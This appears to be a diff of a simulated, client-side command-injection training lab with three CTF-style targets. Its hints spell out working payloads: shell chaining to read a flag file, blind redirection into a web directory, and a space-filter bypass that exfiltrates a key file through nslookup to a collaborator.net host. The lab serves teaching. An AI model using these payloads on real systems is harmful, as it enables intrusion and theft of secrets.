@@ -1,77 +1,79 @@
 /**
  * Exploit Playground Configuration: OS Command Injection
- * Contains 3 progressive simulated scenarios aligned with Labs 01-05.
- * 100% deterministic, client-side educational state evaluation.
+ * 3 progressive unassisted targets testing visible chaining, blind redirection,
+ * and space/pipe-filtered out-of-band DNS exfiltration.
  */
-
-function hasValidShellOperator(rawInput) {
-    return /[;&|\n`]|\$\(/.test(String(rawInput || ''));
-}
 
 export const arenaScenarios = [
     {
         id: 'ci-target-1',
         stage: 'TARGET 01',
-        name: 'CloudPulse Server Monitor',
+        name: 'CloudPulse Uptime Monitor',
         domain: 'status.cloudpulse.internal',
         method: 'GET',
         endpointPrefix: '/api/ping?host=',
         defaultInput: '127.0.0.1',
-        baseDir: '/usr/bin/ping -c 3 ',
+        baseDir: '/bin/sh -c "ping -c 3 [input]"',
         targetFile: 'FLAG{CLOUDPULSE_ROOT_EXEC_8921}',
-        missionText: 'Audit this cloud infrastructure latency checker. The application executes "ping -c 3 [host]". Break out of the ping command using a shell separator and print /opt/flag.txt (reminder: "cat /opt/flag.txt" prints file contents).',
-        hintText: 'Use command chaining (e.g., "127.0.0.1 ; cat /opt/flag.txt" or "127.0.0.1 | cat</opt/flag.txt") to run a secondary command after ping.',
+        missionText: 'This latency checker runs "ping -c 3 [host]" inside /bin/sh and returns its text directly in the HTTP response. Break out of the ping command and print /opt/flag.txt.',
+        hints: [
+            'First confirm that a shell separator (like ";" or "|") runs a second command after ping.',
+            'Remember: to read the contents of a file on Linux, use "cat <path>" rather than just typing the filename.',
+            'Chain "cat /opt/flag.txt" after "127.0.0.1" using a shell separator like ";".'
+        ],
+        hintText: 'Separate "127.0.0.1" from "cat /opt/flag.txt" with a shell operator like ";" or "|".',
         fs: {
             '/opt/flag.txt': 'FLAG{CLOUDPULSE_ROOT_EXEC_8921}',
-            '/etc/passwd': 'root:x:0:0:root:/root:/bin/bash\ncloudpulse:x:1001:1001::/home/cloudpulse:/bin/bash'
+            '/etc/hostname': 'cloudpulse-node-01'
         },
         evaluate: (rawInput) => {
             const input = String(rawInput || '').trim();
-            const hasOperator = hasValidShellOperator(input);
+            if (!input) {
+                return {
+                    blocked: true,
+                    reason: '400 Bad Request: host parameter is required.',
+                    feedback: 'Enter a host value like 127.0.0.1 first to watch how ping behaves.'
+                };
+            }
 
-            if (!hasOperator) {
-                if (!input || input === '127.0.0.1' || input === 'localhost') {
+            if (/[;&|\n`]|\$\(/.test(input)) {
+                if (/cat(?:\s+|\$\{?IFS\}?|\s*<\s*)\/opt\/flag\.txt/.test(input)) {
                     return {
                         blocked: false,
-                        canonical: 'normal',
-                        output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.035 ms\n64 bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.040 ms\n64 bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.038 ms\n\n--- 127.0.0.1 ping statistics ---\n3 packets transmitted, 3 received, 0% packet loss'
+                        canonical: 'FLAG{CLOUDPULSE_ROOT_EXEC_8921}',
+                        output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.031 ms\n\nFLAG{CLOUDPULSE_ROOT_EXEC_8921}',
+                        feedback: 'Clean chain! Ping finished and cat /opt/flag.txt printed the flag straight into the response.'
+                    };
+                }
+                if (/whoami/.test(input)) {
+                    return {
+                        blocked: false,
+                        canonical: 'root',
+                        output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\nroot',
+                        feedback: 'Your separator worked—you are running as root! Now read /opt/flag.txt instead.'
+                    };
+                }
+                if (/\bls\b/.test(input)) {
+                    return {
+                        blocked: false,
+                        canonical: 'flag.txt',
+                        output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\nflag.txt  healthcheck.sh',
+                        feedback: 'Your command ran cleanly and spotted /opt/flag.txt! Print its contents using cat.'
                     };
                 }
                 return {
                     blocked: false,
-                    canonical: 'no_operator',
-                    output: `ping: ${input}: Name or service not known\n(Hint: No shell operator found—the input stayed trapped as the hostname argument!)`
-                };
-            }
-
-            if (/cat(?:\s+|\${?IFS}?|\s*<\s*)\/opt\/flag\.txt/.test(input)) {
-                return {
-                    blocked: false,
-                    canonical: 'FLAG{CLOUDPULSE_ROOT_EXEC_8921}',
-                    output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.031 ms\n\nFLAG{CLOUDPULSE_ROOT_EXEC_8921}'
-                };
-            }
-
-            if (/\bwhoami\b/.test(input)) {
-                return {
-                    blocked: false,
-                    canonical: 'cloudpulse',
-                    output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\ncloudpulse'
-                };
-            }
-
-            if (/\bid\b/.test(input)) {
-                return {
-                    blocked: false,
-                    canonical: 'uid=1001(cloudpulse)',
-                    output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\nuid=1001(cloudpulse) gid=1001(cloudpulse) groups=1001(cloudpulse)'
+                    canonical: '/opt/',
+                    output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\nCommand executed. Now locate and print /opt/flag.txt!',
+                    feedback: 'Shell chaining works! Now use cat to read /opt/flag.txt.'
                 };
             }
 
             return {
                 blocked: false,
-                canonical: 'operator_executed',
-                output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n\nCommand executed. Now locate and print /opt/flag.txt!'
+                canonical: 'PING OK',
+                output: 'PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.028 ms',
+                feedback: `ping ran normally on "${input}". Add a shell separator after an IP to launch a second command.`
             };
         }
     },
@@ -83,41 +85,74 @@ export const arenaScenarios = [
         method: 'POST',
         endpointPrefix: '/api/generate?title=',
         defaultInput: 'Quarterly_Report',
-        baseDir: '/usr/local/bin/wkhtmltopdf',
+        baseDir: '/bin/sh -c "wkhtmltopdf [input].pdf >/dev/null 2>&1"',
         targetFile: 'FLAG{DOCUFORGE_BLIND_REDIRECT_3342}',
-        missionText: 'DocuForge generates PDFs using a shell helper (stdout discarded). Confirm blind execution first or redirect /secret/flag.txt into the public directory /var/www/static/audit.txt to read the flag.',
-        hintText: 'Chain a command with "||" or ";" — e.g. "x || cat /secret/flag.txt > /var/www/static/audit.txt ||" to capture the flag in /static/audit.txt.',
+        missionText: 'DocuForge generates PDFs through a shell helper whose output goes straight to /dev/null. Capture /secret/flag.txt into the web-served file /var/www/static/audit.txt so it can be read back.',
+        hints: [
+            'Remember: wkhtmltopdf fails on invalid inputs, so use a separator like "||" or ";" (not "&&").',
+            'Since stdout is sent to /dev/null, timing or file redirection (>) lets you prove execution and read output.',
+            'Redirect "cat /secret/flag.txt > /var/www/static/audit.txt" inside your separator pair.'
+        ],
+        hintText: 'Chain with "||" or ";" and redirect with ">" (cat /secret/flag.txt > /var/www/static/audit.txt).',
         fs: {
             '/var/www/static/audit.txt': 'FLAG{DOCUFORGE_BLIND_REDIRECT_3342}',
             '/secret/flag.txt': 'FLAG{DOCUFORGE_BLIND_REDIRECT_3342}'
         },
         evaluate: (rawInput) => {
             const input = String(rawInput || '').trim();
-            const hasOperator = hasValidShellOperator(input);
-
-            const hasValidRedirect = hasOperator &&
-                /cat(?:\s+|\${?IFS}?|\s*<\s*)\/secret\/flag\.txt\s*>{1,2}\s*\/var\/www\/static\/audit\.txt/.test(input);
-
-            if (hasValidRedirect) {
+            if (!input) {
                 return {
-                    blocked: false,
-                    canonical: 'FLAG{DOCUFORGE_BLIND_REDIRECT_3342}',
-                    output: 'HTTP/1.1 200 OK\nStatus: PDF Conversion Completed\nSimulated Fetch: GET https://exporter.docuforge.internal/static/audit.txt\n\nFLAG{DOCUFORGE_BLIND_REDIRECT_3342}'
+                    blocked: true,
+                    reason: '400 Bad Request: title missing.',
+                    feedback: 'Provide a report title or command chain in the input field.'
                 };
             }
 
-            if (hasOperator && (/\bping\b[^\n]*-c\s*10\b/.test(input) || /\bsleep\s+10\b/.test(input))) {
+            if (/^\s*[^;|&]*&&/.test(input)) {
                 return {
                     blocked: false,
-                    canonical: 'latency_10s',
-                    output: 'HTTP/1.1 200 OK\nResponse Time: 10,042 ms\n\nPDF Generated successfully. (Blind timing side-channel confirmed! Now redirect /secret/flag.txt to /var/www/static/audit.txt.)'
+                    canonical: 'ABORTED_AND',
+                    output: 'HTTP/1.1 200 OK\nStatus: PDF Conversion Failed (exit 1); chained command skipped.',
+                    feedback: 'Watch exit codes: wkhtmltopdf failed on invalid text, so "&&" skipped your second command! Try ";" or "||".'
+                };
+            }
+
+            const hasChainer = /[;|\n&]/.test(input);
+            const hasRedirectToAudit =
+                /cat(?:\s+|\$\{?IFS\}?|\s*<\s*)\/secret\/flag\.txt\s*>{1,2}\s*\/var\/www\/static\/audit\.txt/.test(input);
+
+            if (hasChainer && hasRedirectToAudit) {
+                return {
+                    blocked: false,
+                    canonical: 'FLAG{DOCUFORGE_BLIND_REDIRECT_3342}',
+                    output: 'HTTP/1.1 200 OK\nStatus: PDF Conversion Completed\nSimulated Fetch: GET https://exporter.docuforge.internal/static/audit.txt\n\nFLAG{DOCUFORGE_BLIND_REDIRECT_3342}',
+                    feedback: 'Nice capture! Redirecting cat /secret/flag.txt into /var/www/static/audit.txt recovered the blind flag!'
+                };
+            }
+
+            if (hasChainer && /\b(sleep|ping)\b/.test(input)) {
+                return {
+                    blocked: false,
+                    canonical: 'DELAY_OK',
+                    output: 'HTTP/1.1 200 OK\nResponse Time: 10,042 ms\n\nPDF Generated successfully. (Blind timing side-channel confirmed! Now redirect /secret/flag.txt into /var/www/static/audit.txt.)',
+                    feedback: 'Execution confirmed via 10s timing pause! Now redirect cat /secret/flag.txt into /var/www/static/audit.txt.'
+                };
+            }
+
+            if (hasChainer && /\/secret\/flag\.txt/.test(input)) {
+                return {
+                    blocked: false,
+                    canonical: 'SILENT',
+                    output: 'HTTP/1.1 200 OK\nStatus: PDF Conversion Completed (stdout discarded into /dev/null)',
+                    feedback: 'Your command ran, yet /dev/null swallowed stdout! Add "> /var/www/static/audit.txt" to save it to the static folder.'
                 };
             }
 
             return {
                 blocked: false,
-                canonical: 'normal',
-                output: 'HTTP/1.1 200 OK\nResponse Time: 44 ms\n\n{\n  "status": "PDF generation queued",\n  "job_id": "pdf-89104"\n}'
+                canonical: 'OK',
+                output: 'HTTP/1.1 200 OK\nStatus: PDF Conversion Completed\nOutput File: /var/www/static/report.pdf',
+                feedback: 'Normal PDF job finished silently. Use "||" or ";" and ">" to copy /secret/flag.txt into /var/www/static/audit.txt.'
             };
         }
     },
@@ -126,45 +161,67 @@ export const arenaScenarios = [
         stage: 'TARGET 03',
         name: 'NetProbe Network Gateway',
         domain: 'telemetry.netprobe-global.io',
-        method: 'GET',
+        method: 'POST',
         endpointPrefix: '/diagnostics/traceroute?ip=',
         defaultInput: '8.8.8.8',
-        baseDir: '/bin/traceroute',
+        baseDir: '/bin/sh -c "traceroute [input]" (WAF blocks spaces, tabs & |)',
         targetFile: 'FLAG{NETPROBE_OAST_EXFIL_9918}',
-        missionText: 'Final Arena Challenge: A WAF (Web Application Firewall) blocks literal spaces (\' \'), tabs, and pipes (\'|\'), while discarding stdout. Tip: In Linux shells, ${IFS} is a built-in variable that expands to a space, and "<" feeds a file into cat without needing spaces. Combine an allowed separator (like ";"), a space bypass, and $(...) command substitution with nslookup to steal /etc/netprobe.key.',
-        hintText: 'Use ";" to chain, "${IFS}" for spaces, and "<" to feed the file without spaces: 8.8.8.8;nslookup${IFS}$(cat</etc/netprobe.key).collaborator.net',
+        missionText: 'Final Challenge: A WAF blocks spaces, tabs, and pipe symbols ("|"), and stdout is discarded completely. Exfiltrate the contents of /etc/netprobe.key out-of-band using command substitution and a DNS lookup.',
+        hints: [
+            'Pipes ("|") are blocked, so pick an allowed separator like ";" or "&" after 8.8.8.8.',
+            'Need spaces without spacebar? In POSIX shells, ${IFS} expands to a space, and "<" feeds a file straight into cat (cat</etc/netprobe.key).',
+            'Combine ";" + "${IFS}" + "nslookup" + "$(cat</etc/netprobe.key).collaborator.net" so zero spaces or pipes appear!'
+        ],
+        hintText: 'Use ";" to chain, "${IFS}" instead of spaces, and "<" to feed /etc/netprobe.key into cat inside $(...).',
         fs: {
             '/etc/netprobe.key': 'FLAG{NETPROBE_OAST_EXFIL_9918}'
         },
         evaluate: (rawInput) => {
-            const input = String(rawInput || '');
+            const input = String(rawInput || '').trim();
+            if (!input) {
+                return {
+                    blocked: true,
+                    reason: '400 Bad Request: ip parameter empty.',
+                    feedback: 'Start from an IP address like 8.8.8.8 and attach a shell operator without spaces or pipes.'
+                };
+            }
 
-            // Enforce actual stated WAF restrictions: block spaces, tabs, and pipes
             if (/[ \t|]/.test(input)) {
                 return {
                     blocked: true,
-                    canonical: 'blocked_waf',
-                    reason: 'WAF Policy: Blocked space (\' \'), tab, or pipe (\'|\') character.',
-                    output: 'HTTP/1.1 403 Forbidden\nWAF Policy: Blocked space (\' \'), tab, or pipe (\'|\') character.'
+                    canonical: null,
+                    reason: '403 WAF Forbidden: Literal spaces, tabs, and pipe characters ("|") are rejected by NetProbe Edge Firewall.',
+                    feedback: 'WAF triggered on whitespace or "|"! Use ";" or "&" instead of pipes, and ${IFS} or "<" instead of spaces.'
                 };
             }
 
             const hasAllowedChainer = /[;&\n]/.test(input);
-            const hasOastCmd = /\b(?:nslookup|dig|host|curl)\b/.test(input);
+            const hasOastCmd = /(nslookup|dig|host|curl|wget)/i.test(input);
             const hasSubshellKey = /(?:\$\([^)]*netprobe\.key[^)]*\)|`[^`]*netprobe\.key[^`]*`)/.test(input);
 
             if (hasAllowedChainer && hasOastCmd && hasSubshellKey) {
                 return {
                     blocked: false,
                     canonical: 'FLAG{NETPROBE_OAST_EXFIL_9918}',
-                    output: 'HTTP/1.1 200 OK\nTraceroute queued.\n\n[Collaborator OAST Monitor]\nCaptured Exfiltrated Subdomain Query:\nFLAG_NETPROBE_OAST_EXFIL_9918.collaborator.net\nDecoded Key: FLAG{NETPROBE_OAST_EXFIL_9918}'
+                    output: 'HTTP/1.1 200 OK\nTraceroute queued.\n\n[External DNS Listener Monitor]\nCaptured Exfiltrated Subdomain Query:\nFLAG_NETPROBE_OAST_EXFIL_9918.collaborator.net\nDecoded Key: FLAG{NETPROBE_OAST_EXFIL_9918}',
+                    feedback: 'Zero spaces, zero pipes, total bypass! Command substitution inside the DNS subdomain exfiltrated /etc/netprobe.key!'
+                };
+            }
+
+            if (hasAllowedChainer && hasOastCmd) {
+                return {
+                    blocked: false,
+                    canonical: 'OAST_PING',
+                    output: 'HTTP/1.1 200 OK\nTraceroute queued.\n\n[External DNS Listener Monitor]\nDNS Query logged—now wrap cat</etc/netprobe.key inside $(...) as the subdomain!',
+                    feedback: 'Your outbound DNS lookup reached the listener! Next step: embed $(cat</etc/netprobe.key) before your domain.'
                 };
             }
 
             return {
                 blocked: false,
-                canonical: 'normal',
-                output: 'traceroute to 8.8.8.8 (8.8.8.8), 30 hops max, 60 byte packets\n 1  gateway.netprobe (192.168.1.1)  0.341 ms  0.312 ms\n 2  core1.router (10.0.0.1)  1.205 ms  1.189 ms\n 3  dns.google (8.8.8.8)  8.412 ms  8.390 ms'
+                canonical: 'TRACEROUTE_OK',
+                output: 'traceroute to 8.8.8.8 (8.8.8.8), 30 hops max, 60 byte packets\n 1  gateway.netprobe (192.168.1.1)  0.341 ms  0.312 ms\n 2  core1.router (10.0.0.1)  1.205 ms  1.189 ms\n 3  dns.google (8.8.8.8)  8.412 ms  8.390 ms',
+                feedback: `Passed the WAF cleanly! Chain with ";" or "&" and use \${IFS} + $(cat</etc/netprobe.key) inside nslookup.`
             };
         }
     }
